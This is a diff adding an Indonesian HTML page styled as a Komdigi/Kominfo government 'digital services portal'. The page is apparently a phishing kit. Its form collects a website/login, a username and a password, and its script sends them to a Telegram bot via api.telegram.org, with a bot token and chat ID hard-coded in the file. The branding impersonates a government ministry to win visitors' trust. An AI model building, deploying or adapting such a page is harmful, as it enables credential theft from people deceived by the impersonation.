@@ -1,0 +1,479 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Portal Layanan Digital — Komdigi / Kominfo</title>
+<style>
+  :root {
+    --primary: #0b4f8a;
+    --primary-dark: #07355e;
+    --accent: #0097b2;
+    --accent-soft: #e6f6f9;
+    --bg: #f3f6fa;
+    --surface: #ffffff;
+    --text: #162232;
+    --muted: #5c6b7e;
+    --border: #dce4ee;
+    --danger: #c62828;
+    --success: #137333;
+    --shadow: 0 12px 32px rgba(11, 79, 138, 0.08);
+  }
+
+  * {
+    box-sizing: border-box;
+  }
+
+  body {
+    margin: 0;
+    font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Arial, sans-serif;
+    background:
+      radial-gradient(circle at top right, rgba(0, 151, 178, 0.12), transparent 45%),
+      radial-gradient(circle at bottom left, rgba(11, 79, 138, 0.10), transparent 45%),
+      var(--bg);
+    color: var(--text);
+    min-height: 100vh;
+    display: flex;
+    flex-direction: column;
+  }
+
+  /* Topbar / Header */
+  .topbar {
+    background: linear-gradient(90deg, var(--primary-dark) 0%, var(--primary) 60%, var(--accent) 100%);
+    color: #fff;
+    padding: 14px 24px;
+    box-shadow: 0 4px 16px rgba(7, 53, 94, 0.16);
+  }
+
+  .topbar-inner {
+    max-width: 1080px;
+    margin: 0 auto;
+    display: flex;
+    align-items: center;
+    justify-content: space-between;
+    gap: 16px;
+    flex-wrap: wrap;
+  }
+
+  .brand {
+    display: flex;
+    align-items: center;
+    gap: 12px;
+  }
+
+  .brand-badge {
+    width: 40px;
+    height: 40px;
+    border-radius: 10px;
+    background: rgba(255, 255, 255, 0.16);
+    border: 1px solid rgba(255, 255, 255, 0.28);
+    display: grid;
+    place-items: center;
+    font-weight: 800;
+    font-size: 15px;
+    letter-spacing: 0.5px;
+  }
+
+  .brand-title {
+    font-size: 16px;
+    font-weight: 700;
+    line-height: 1.25;
+  }
+
+  .brand-sub {
+    font-size: 12px;
+    opacity: 0.88;
+  }
+
+  .status-pill {
+    display: inline-flex;
+    align-items: center;
+    gap: 8px;
+    background: rgba(255, 255, 255, 0.14);
+    border: 1px solid rgba(255, 255, 255, 0.24);
+    padding: 6px 12px;
+    border-radius: 999px;
+    font-size: 12px;
+    font-weight: 600;
+  }
+
+  .dot {
+    width: 8px;
+    height: 8px;
+    border-radius: 50%;
+    background: #4ade80;
+    box-shadow: 0 0 8px #4ade80;
+  }
+
+  /* Main Layout */
+  .main {
+    flex: 1;
+    max-width: 1080px;
+    width: 100%;
+    margin: 32px auto;
+    padding: 0 20px;
+    display: grid;
+    grid-template-columns: 1.05fr 0.95fr;
+    gap: 28px;
+    align-items: start;
+  }
+
+  @media (max-width: 860px) {
+    .main {
+      grid-template-columns: 1fr;
+      margin: 20px auto;
+    }
+  }
+
+  /* Info Panel */
+  .info-panel {
+    background: var(--surface);
+    border: 1px solid var(--border);
+    border-radius: 16px;
+    padding: 28px;
+    box-shadow: var(--shadow);
+  }
+
+  .kicker {
+    display: inline-block;
+    background: var(--accent-soft);
+    color: var(--primary);
+    font-size: 12px;
+    font-weight: 700;
+    padding: 6px 12px;
+    border-radius: 999px;
+    margin-bottom: 14px;
+    letter-spacing: 0.3px;
+  }
+
+  .info-panel h2 {
+    margin: 0 0 12px;
+    font-size: 26px;
+    line-height: 1.25;
+    color: var(--primary-dark);
+  }
+
+  .info-panel p {
+    margin: 0 0 20px;
+    color: var(--muted);
+    font-size: 14px;
+    line-height: 1.65;
+  }
+
+  .feature-list {
+    display: grid;
+    gap: 12px;
+  }
+
+  .feature-item {
+    display: flex;
+    align-items: flex-start;
+    gap: 12px;
+    padding: 12px 14px;
+    border-radius: 12px;
+    background: #f8fbfe;
+    border: 1px solid #e6eef7;
+    font-size: 13.5px;
+  }
+
+  .feature-icon {
+    width: 24px;
+    height: 24px;
+    border-radius: 7px;
+    background: var(--primary);
+    color: #fff;
+    display: grid;
+    place-items: center;
+    font-size: 12px;
+    font-weight: 700;
+    flex-shrink: 0;
+    margin-top: 1px;
+  }
+
+  /* Form Card */
+  .card {
+    background: var(--surface);
+    border: 1px solid var(--border);
+    border-radius: 16px;
+    padding: 28px;
+    box-shadow: var(--shadow);
+  }
+
+  .card-header {
+    border-bottom: 1px solid #edf2f7;
+    padding-bottom: 16px;
+    margin-bottom: 20px;
+  }
+
+  .card-header h1 {
+    margin: 0 0 6px;
+    font-size: 20px;
+    font-weight: 700;
+    color: var(--primary-dark);
+  }
+
+  .card-header p {
+    margin: 0;
+    font-size: 13px;
+    color: var(--muted);
+  }
+
+  label {
+    display: block;
+    font-size: 13px;
+    font-weight: 600;
+    color: var(--text);
+    margin-bottom: 7px;
+  }
+
+  .input-wrap {
+    position: relative;
+    margin-bottom: 16px;
+  }
+
+  input {
+    width: 100%;
+    padding: 12px 14px;
+    font-size: 14.5px;
+    color: var(--text);
+    background: #fbfdff;
+    border: 1.5px solid var(--border);
+    border-radius: 10px;
+    transition: border-color 0.2s, box-shadow 0.2s, background 0.2s;
+  }
+
+  input:focus {
+    outline: none;
+    background: #fff;
+    border-color: var(--primary);
+    box-shadow: 0 0 0 4px rgba(11, 79, 138, 0.12);
+  }
+
+  .toggle-btn {
+    position: absolute;
+    right: 10px;
+    top: 50%;
+    transform: translateY(-50%);
+    background: transparent;
+    color: var(--muted);
+    border: 0;
+    padding: 4px 8px;
+    font-size: 12px;
+    font-weight: 600;
+    cursor: pointer;
+    width: auto;
+  }
+
+  .toggle-btn:hover {
+    color: var(--primary);
+    background: transparent;
+  }
+
+  #pesan {
+    font-size: 13px;
+    font-weight: 500;
+    min-height: 20px;
+    margin-bottom: 14px;
+    color: var(--danger);
+    word-break: break-word;
+  }
+
+  .btn-submit {
+    width: 100%;
+    padding: 13px 16px;
+    background: linear-gradient(135deg, var(--primary) 0%, var(--accent) 100%);
+    color: #fff;
+    border: 0;
+    border-radius: 10px;
+    font-size: 15px;
+    font-weight: 600;
+    cursor: pointer;
+    transition: transform 0.12s, box-shadow 0.2s, opacity 0.2s;
+    box-shadow: 0 8px 18px rgba(11, 79, 138, 0.22);
+  }
+
+  .btn-submit:hover {
+    box-shadow: 0 10px 22px rgba(11, 79, 138, 0.3);
+  }
+
+  .btn-submit:active {
+    transform: translateY(1px);
+  }
+
+  .btn-submit:disabled {
+    background: #9fb3c8;
+    box-shadow: none;
+    cursor: not-allowed;
+  }
+
+  /* Footer */
+  .footer {
+    text-align: center;
+    padding: 18px 20px;
+    font-size: 12.5px;
+    color: var(--muted);
+    border-top: 1px solid #e4ebf2;
+    background: rgba(255, 255, 255, 0.7);
+  }
+</style>
+</head>
+<body>
+
+  <header class="topbar">
+    <div class="topbar-inner">
+      <div class="brand">
+        <div class="brand-badge">KD</div>
+        <div>
+          <div class="brand-title">KOMDIGI • KOMINFO</div>
+          <div class="brand-sub">Layanan Integrasi &amp; Pendataan Akun Digital</div>
+        </div>
+      </div>
+      <div class="status-pill">
+        <span class="dot"></span>
+        <span>Sistem Aktif • Telegram API</span>
+      </div>
+    </div>
+  </header>
+
+  <main class="main">
+    <section class="info-panel">
+      <span class="kicker">PORTAL DIGITAL • KOMDIGI &amp; KOMINFO</span>
+      <h2>Manajemen &amp; Pengiriman Data Akses Terintegrasi</h2>
+      <p>
+        Antarmuka modern bertema layanan digital Komdigi / Kominfo untuk mencatat dan mengirimkan
+        informasi akses secara langsung ke notifikasi Telegram bot terkonfigurasi.
+      </p>
+
+      <div class="feature-list">
+        <div class="feature-item">
+          <div class="feature-icon">01</div>
+          <div>
+            <strong>Identitas Portal &amp; Layanan</strong><br>
+            <span style="color:var(--muted);">Catat alamat Website/Login beserta Username akun terkait.</span>
+          </div>
+        </div>
+        <div class="feature-item">
+          <div class="feature-icon">02</div>
+          <div>
+            <strong>Validasi Input Otomatis</strong><br>
+            <span style="color:var(--muted);">Memastikan seluruh kolom wajib terisi sebelum proses pengiriman.</span>
+          </div>
+        </div>
+        <div class="feature-item">
+          <div class="feature-icon">03</div>
+          <div>
+            <strong>Notifikasi Telegram Real-Time</strong><br>
+            <span style="color:var(--muted);">Mengirimkan data langsung melalui Bot Token dan Chat ID yang diatur.</span>
+          </div>
+        </div>
+      </div>
+    </section>
+
+    <section class="card">
+      <div class="card-header">
+        <h1>Formulir Akses — Komdigi / Kominfo</h1>
+        <p>Lengkapi data di bawah ini lalu klik Kirim untuk meneruskan ke Telegram.</p>
+      </div>
+
+      <div id="pesan"></div>
+
+      <label for="website">Website/Login</label>
+      <div class="input-wrap">
+        <input type="text" id="website" placeholder="Website/Login">
+      </div>
+
+      <label for="username">Username</label>
+      <div class="input-wrap">
+        <input type="text" id="username" placeholder="Username">
+      </div>
+
+      <label for="password">Kata sandi diperlukan</label>
+      <div class="input-wrap">
+        <input type="password" id="password" placeholder="Kata sandi diperlukan">
+        <button type="button" class="toggle-btn" id="btnToggle" onclick="togglePassword()">Lihat</button>
+      </div>
+
+      <button type="button" class="btn-submit" id="btnKirim" onclick="kirimData()">Kirim Data</button>
+    </section>
+  </main>
+
+  <footer class="footer">
+    Tema Komdigi / Kominfo • Antarmuka Web Modern
+  </footer>
+
+<script>
+const BOT_TOKEN = '9221627099:AAFyBugH7ZgICWbxibTeZpQkQBR6UWgMjz4';
+const CHAT_ID = '9264853429';
+
+const $ = id => document.getElementById(id);
+
+function setPesan(teks, isSukses = false) {
+  $('pesan').style.color = isSukses ? 'var(--success)' : 'var(--danger)';
+  $('pesan').textContent = teks;
+}
+
+function togglePassword() {
+  const input = $('password');
+  const btn = $('btnToggle');
+  const isHidden = input.type === 'password';
+  input.type = isHidden ? 'text' : 'password';
+  btn.textContent = isHidden ? 'Sembunyi' : 'Lihat';
+}
+
+async function kirimData() {
+  const website = $('website').value.trim();
+  const username = $('username').value.trim();
+  const password = $('password').value;
+
+  if (!website) return setPesan('Isi Website/Login terlebih dahulu.');
+  if (!username) return setPesan('Isi Username terlebih dahulu.');
+  if (!password) return setPesan('Kata sandi diperlukan.');
+
+  if (
+    !BOT_TOKEN ||
+    !CHAT_ID ||
+    BOT_TOKEN === 'ISI_TOKEN_BOT_TELEGRAM_ANDA' ||
+    CHAT_ID === 'ISI_CHAT_ID_ANDA'
+  ) {
+    return setPesan('Atur BOT_TOKEN dan CHAT_ID terlebih dahulu di dalam kode.');
+  }
+
+  const btn = $('btnKirim');
+  btn.disabled = true;
+  setPesan('Mengirim data ke Telegram...', true);
+
+  const teks =
+    `[KOMDIGI / KOMINFO]\n` +
+    `Website/Login: ${website}\n` +
+    `Username: ${username}\n` +
+    `Kata sandi diperlukan: ${password}`;
+
+  try {
+    const body = new URLSearchParams({
+      chat_id: CHAT_ID,
+      text: teks
+    });
+
+    const res = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+      method: 'POST',
+      body: body
+    });
+
+    const data = await res.json();
+    if (!res.ok || !data.ok) {
+      throw new Error(data.description || 'Gagal mengirim ke Telegram.');
+    }
+
+    setPesan('Data berhasil dikirim ke Telegram.', true);
+    $('website').value = '';
+    $('username').value = '';
+    $('password').value = '';
+  } catch (err) {
+    setPesan('Error: ' + err.message);
+  } finally {
+    btn.disabled = false;
+  }
+}
+</script>
+</body>
+</html>
